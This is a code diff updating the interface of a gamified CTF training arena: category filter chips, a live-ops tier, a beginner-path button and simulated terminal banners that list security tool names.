         className: `cmd-ctf-dock-btn${tierKey === 'all' ? ' is-on' : ''}`,
         'data-qtier': tierKey,
-        text: tierKey === 'all' ? `ALL ${CTF_QUEST_CHAIN.length}` : (tierKey === 'bounty' ? '🐞 50 BOUNTIES' : tierKey.toUpperCase()),
+        text: tierKey === 'all'
+          ? `ALL ${CTF_QUEST_CHAIN.length}`
+          : (tierKey === 'live' ? '⚡ LIVE OPS' : (tierKey === 'bounty' ? '🐞 50 BOUNTIES' : tierKey.toUpperCase())),
         onClick: () => {
           ctfExplorerFilter = tierKey;
+          if (tierKey === 'live' && ctfExplorerCatFilter !== 'ALL') {
+            const hasAny = CTF_QUEST_CHAIN.some((q) => q.missionType === 'live-action' && q.category === ctfExplorerCatFilter);
+            if (!hasAny) ctfExplorerCatFilter = 'ALL';
+          }
+          renderCtfExplorerModal();
+        }
+      }));
+    });
+
+    ['ALL', 'Web', 'Crypto', 'Forensics', 'OSINT', 'Reversing', 'Pwn', 'Stego', 'Misc', 'Mobile & Hardware'].forEach((catKey) => {
+      ctfExplorerCatBtns.push(SEC.el('button', {
+        type: 'button',
+        className: `cmd-ctf-chip-btn${catKey === 'ALL' ? ' is-on' : ''}`,
+        'data-qcat': catKey,
+        text: catKey === 'ALL' ? 'ALL 9 CATS' : (catKey === 'Mobile & Hardware' ? 'MOBILE & HW' : catKey.toUpperCase()),
+        onClick: () => {
+          ctfExplorerCatFilter = catKey;
           renderCtfExplorerModal();
         }
       }));
@@ -13987,12 +14662,21 @@
       }
     });
 
-    const ctfExplorerPopEl = SEC.el('div', { className: 'cmd-ctf-explorer-pop is-hidden', role: 'dialog', 'aria-label': `${CTF_QUEST_CHAIN.length}-Challenge Quest Explorer` }, [
+    const ctfExplorerPopEl = SEC.el('div', { className: 'cmd-ctf-explorer-pop is-hidden', role: 'dialog', 'aria-label': `${CTF_QUEST_CHAIN.length}-Mission 9-Category Explorer` }, [
       SEC.el('div', { className: 'cmd-ctf-explorer-head' }, [
-        SEC.el('span', { text: `${CTF_QUEST_CHAIN.length}-CHALLENGE REAL-TIME TRAINING EXPLORER // SOLVED TASKS PERMANENTLY LOCKED` }),
+        SEC.el('span', { text: `${CTF_QUEST_CHAIN.length}-MISSION FS-OS ARENA // 9 CATEGORIES • LIVE OPS + LAB CTFs` }),
         SEC.el('div', { className: 'cmd-ctf-dock-group' }, [
           ...ctfExplorerFilterBtns,
           ctfHideSolvedBtn,
+          SEC.el('button', {
+            type: 'button',
+            className: 'cmd-ctf-dock-btn',
+            text: '🧭 BEGINNER PATH',
+            onClick: () => {
+              ctfExplorerPopEl.classList.add('is-hidden');
+              runFromHudChip('path');
+            }
+          }),
           SEC.el('button', {
             type: 'button',
             className: 'cmd-ctf-dock-btn cmd-ctf-dock-btn--accent',
@@ -14001,6 +14685,7 @@
           })
         ])
       ]),
+      SEC.el('div', { className: 'cmd-ctf-explorer-cats' }, ctfExplorerCatBtns),
       ctfExplorerListEl
     ]);
 
@@ -15290,21 +15975,25 @@
       ];
       streamMiniTerm(ctfTty1Body, tty1Lines, 140, 65, () => { ctfTty1Body.scrollTop = 0; });
 
-      // TTY2: Interactive Tier Hop, 50 Bug Bounties, Plot Twists & Built-In Crypto/Codec Lab
+      // TTY2: Interactive 9-Category Cyber-Range Toolkit, Beginner Path, Notes & Codec Lab
       streamMiniTerm(ctfTty2Body, [
-        [`fs-os@tty2:~$ arena --menu // ${CTF_QUEST_CHAIN.length} TASKS`, 'cmd'],
-        ['  codec | twist | sitrep | bounties | boxes', 'ok'],
-        ['  autodecode | vigenere-dec | aes-dec | hop next', 'sys']
+        [`fs-os@tty2:~$ arena --9cats // ${CTF_QUEST_CHAIN.length} MISSIONS`, 'cmd'],
+        ['  nmap | dirb | curl | ps aux | pcap | dig', 'ok'],
+        ['  exiftool | objdump | checksec | apk-inspect', 'sys']
       ], 260, 65, () => {
         const chipRow = SEC.el('div', { className: 'cmd-ctf-chips' }, [
+          ['🧭 PATH', 'path', true],
           [`${CTF_QUEST_CHAIN.length} QUESTS`, 'quests', true],
-          ['🔐 VPN SETUP', 'vpn-guide', true],
-          ['🧪 12 LAB VMs', 'boxes', true],
-          ['🐞 50 BOUNTIES', 'bounties', false],
-          ['🔐 CODEC LAB', 'codec', true],
-          ['⚡ PLOT TWIST', 'twist', true],
+          ['🔍 NMAP', 'nmap 10.10.14.11', true],
+          ['⚙ PS AUX', 'ps aux', false],
+          ['📡 PCAPS', 'pcap list', false],
+          ['🖼 STEGO', 'exiftool list', false],
+          ['🔬 CHECKSEC', 'checksec list', false],
+          ['🔐 CODEC', 'codec', true],
+          ['📝 NOTES', 'notes', false],
+          ['⚡ TWIST', 'twist', false],
           ['HOP NEXT', 'hop next', false],
-          ['35+ TOOLS', 'tools', false]
+          ['95+ TOOLS', 'tools', false]
         ].map(([lbl, cmdStr, isPrimary]) => SEC.el('button', {
           type: 'button',
           className: `cmd-ctf-chip-btn${isPrimary ? ' cmd-ctf-chip-btn--primary' : ''}`,
@@ -15318,9 +16007,9 @@
       // TTY3: Live Continuous Real-Time Training & Plot Twist SOC Sensor
       streamMiniTerm(ctfTty3Body, [
         ['fs-os@tty3:~$ tail -f /var/log/arena/sensor.log', 'cmd'],
-        [`[INIT] TRAINING ARENA armed :: ${CTF_QUEST_CHAIN.length} Quests + 50 Bounties + 12 Plot Twists`, 'ok'],
-        ['[OP]   Operation: Phantom Meridian — Live Incident Storyline ACTIVE', 'warn'],
-        ['[SEAL] Conquer 200/200 -> Unlock FULL WORLD + Wall of Fame!', 'sys']
+        [`[INIT] FS-OS ARENA armed :: ${CTF_QUEST_CHAIN.length} Missions • 9 Categories • 114 Live Ops`, 'ok'],
+        ['[OP]   Live Virtual Linux + Network + Stego + Reversing + Binary + Mobile/HW Lab', 'warn'],
+        [`[SEAL] Conquer ${CTF_QUEST_CHAIN.length}/${CTF_QUEST_CHAIN.length} -> Unlock FULL WORLD + Wall of Fame!`, 'sys']
       ], 390, 75);
 
       const ambientRadarLines = [
